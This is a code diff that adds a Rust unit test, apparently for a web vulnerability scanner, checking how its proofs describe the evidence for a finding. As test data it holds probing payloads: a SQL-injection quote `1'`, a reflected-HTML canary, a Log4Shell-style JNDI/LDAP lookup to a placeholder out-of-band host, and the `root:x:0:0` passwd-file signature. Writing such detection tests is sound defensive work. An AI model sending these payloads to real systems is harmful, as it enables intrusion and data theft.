@@ -710,3 +710,40 @@ fn the_differential_masks_injected_values() {
     assert!(d.stable(&[&a, &a], &[] as &[&str]));
     assert!(!d.stable(&[], &[] as &[&str]));
 }
+
+#[test]
+fn proofs_say_what_to_look_for_and_the_control() {
+    let mut p = Proof::new(ProofKind::Error {
+        signatures: vec!["SQL syntax".into()],
+    });
+    p.point = Some("query:id".into());
+    p.payload = Some("1'".into());
+    p.original = Some("7".into());
+    assert_eq!(
+        p.look_for(),
+        "Send the payload `1'` at `query:id`: the response shows an error matching /SQL syntax/."
+    );
+    assert_eq!(
+        p.control().unwrap(),
+        "With the original value `7`, or a harmless value of the same length, no such error appears."
+    );
+    let r = Proof::new(ProofKind::Reflection {
+        template: "<b>{canary}</b>".into(),
+        marker: "<b>{canary}</b>".into(),
+    });
+    assert!(
+        r.look_for().contains("`<b>{canary}</b>`"),
+        "{}",
+        r.look_for()
+    );
+    let o = Proof::new(ProofKind::Oob {
+        template: "${jndi:ldap://{oob}/a}".into(),
+    });
+    assert!(o.control().is_none());
+    let g = Proof::generic(None, None, "root:x:0:0");
+    assert_eq!(
+        g.look_for(),
+        "Send the request: the response shows `root:x:0:0`."
+    );
+    assert_eq!(g.control().unwrap(), "With the original value it does not.");
+}
